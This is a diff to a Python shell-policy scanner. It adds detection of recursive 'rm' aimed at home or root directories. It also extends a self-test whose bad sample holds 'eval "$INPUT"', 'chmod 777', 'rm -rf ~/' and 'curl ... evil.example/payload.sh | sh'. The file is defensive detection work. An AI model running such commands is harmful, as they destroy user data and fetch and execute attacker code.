@@ -1089,6 +1089,48 @@ def strip_heredocs_for_shell_scan(script: str) -> str:
     return "\n".join(out)
 
 
+def _is_destructive_rm_target(raw_tok: str) -> bool:
+    tok = raw_tok.strip("\"'")
+    return (
+        tok == "~"
+        or tok.startswith("~/")
+        or tok == "$HOME"
+        or tok.startswith("$HOME/")
+        or tok == "${HOME}"
+        or tok.startswith("${HOME}/")
+        or tok in {"/", "/home", "/home/", "/Users", "/Users/", "/root", "/root/"}
+    )
+
+
+def _has_destructive_rm_home_or_root(code_line: str) -> bool:
+    for seg in re.split(r"[;|&]", code_line):
+        toks = seg.split()
+        idx = 0
+        while idx < len(toks) and toks[idx] in {"sudo", "env", "command"}:
+            idx += 1
+        if idx >= len(toks) or toks[idx] not in {"rm", "/bin/rm", "/usr/bin/rm"}:
+            continue
+        recursive = False
+        end_of_flags = False
+        targets: List[str] = []
+        for arg in toks[idx + 1 :]:
+            if not end_of_flags and arg == "--":
+                end_of_flags = True
+                continue
+            if not end_of_flags and arg.startswith("--"):
+                if arg == "--recursive":
+                    recursive = True
+                continue
+            if not end_of_flags and arg.startswith("-") and len(arg) > 1:
+                if "r" in arg[1:] or "R" in arg[1:]:
+                    recursive = True
+                continue
+            targets.append(arg)
+        if recursive and any(_is_destructive_rm_target(t) for t in targets):
+            return True
+    return False
+
+
 def scan_shell_block(script: str, is_multiline: bool, policy_shell: Dict[str, Any]) -> List[str]:
     viols: List[str] = []
     if is_multiline and "set -euo pipefail" not in script:
@@ -1101,12 +1143,14 @@ def scan_shell_block(script: str, is_multiline: bool, policy_shell: Dict[str, An
             code_line = raw_line.split("#", 1)[0]
             if sub in code_line:
                 viols.append(f"token:{sub.strip()}")
-    # Forbid curl/wget piped to sh/bash outside explicitly pinned bootstrap URLs.
+    # Forbid recursive rm targeting home/root directories and unpinned fetch piped to shell.
     allow_urls = set(policy_shell["pinned_bootstrap_allowlist"])
     for raw_line in joined.splitlines():
         code_line = raw_line.split("#", 1)[0].strip()
         if not code_line:
             continue
+        if _has_destructive_rm_home_or_root(code_line):
+            viols.append("destructive:rm_home_or_root")
         has_fetch = bool(re.search(r"\b(curl|wget)\b", code_line))
         has_pipe_sh = bool(re.search(r"\|\s*(?:/usr/bin/|/bin/)?(?:env\s+)?(?:sh|bash)\b", code_line))
         if has_fetch and has_pipe_sh:
@@ -1658,15 +1702,15 @@ def run_adversarial_traps(policy: Dict[str, Any]) -> Tuple[bool, str, List[str]]
     )
     traps.append(("T7_JAVA", t7_ok))
 
-    # Trap 8: Shell / Workflow injection (missing set -euo pipefail, eval, chmod 777, unpinned curl|sh)
-    sh_bad = "eval \"$INPUT\"\nchmod 777 /tmp/x\ncurl -sSf https://evil.example/payload.sh | sh\n"
+    # Trap 8: Shell / Workflow injection (missing set -euo pipefail, eval, chmod 777, unpinned curl|sh, home wipe)
+    sh_bad = "eval \"$INPUT\"\nchmod 777 /tmp/x\nrm -rf ~/\ncurl -sSf https://evil.example/payload.sh | sh\n"
     sh_good = (
         "set -euo pipefail\n"
         "curl -sSf https://raw.githubusercontent.com/leanprover/elan/master/elan-init.sh "
         "| sh -s -- -y\n"
     )
     t8_ok = (
-        len(scan_shell_block(sh_bad, True, langs["shell"])) >= 4
+        len(scan_shell_block(sh_bad, True, langs["shell"])) >= 5
         and len(scan_shell_block(sh_good, True, langs["shell"])) == 0
     )
     traps.append(("T8_SHELL_INJECTION", t8_ok))
